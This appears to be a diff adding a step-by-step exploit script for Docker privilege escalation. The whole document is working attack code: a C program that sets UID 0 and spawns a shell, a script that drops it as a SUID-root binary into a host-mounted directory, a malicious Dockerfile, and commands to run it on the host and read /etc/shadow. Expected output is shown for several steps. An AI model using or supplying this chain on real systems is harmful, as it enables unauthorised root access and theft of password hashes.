@@ -1,0 +1,50 @@
+# Step 1: Write a simple C program that spawns a root shell
+cat > shell.c << 'EOF'
+int main() {
+    setuid(0);               // Force UID to root
+    system("/bin/sh");       // Spawn a root shell
+    return 0;
+}
+EOF
+
+# Step 2: Write a helper shell script to copy the binary to host via a shared mount
+cat > shellscript.sh << 'EOF'
+#!/bin/bash
+cp shell /shared/shell        # Copy compiled binary into host-mounted dir
+chmod 4777 /shared/shell      # Set SUID bit so it always runs as root
+EOF
+chmod +x shellscript.sh
+
+# Step 3: Create a Dockerfile to build the malicious container
+cat > Dockerfile << 'EOF'
+FROM alpine:latest
+COPY shell.c shellscript.sh . # Copy exploit files into container
+RUN apk add --no-cache gcc musl-dev    # Install compiler inside container
+RUN gcc shell.c -o shell               # Compile exploit binary
+ENTRYPOINT ["./shellscript.sh"]        # Run script on container start
+EOF
+
+# Step 4: Build the malicious Docker image
+docker build --rm -t privesc .
+
+# Step 5: Run the container with a host directory mounted (e.g., /tmp)
+docker run --rm -v /tmp:/shared privesc
+
+# (At this point, the container drops a SUID root shell binary into /tmp on the host)
+
+# Step 6: On the host machine, go to /tmp and verify binary
+cd /tmp
+ls -l shell
+# -rwsrwxrwx 1 root root ... shell   <-- Note the 's' (SUID bit)
+
+# Step 7: Run the malicious binary -> gain root privileges
+./shell
+
+# Step 8: Confirm you are now root
+id
+# uid=0(root) gid=1000(docker) groups=...
+
+# Step 9: Proof of access by reading a root-only file
+cat /etc/shadow
+# (You can now see password hashes of all users on the host)
+
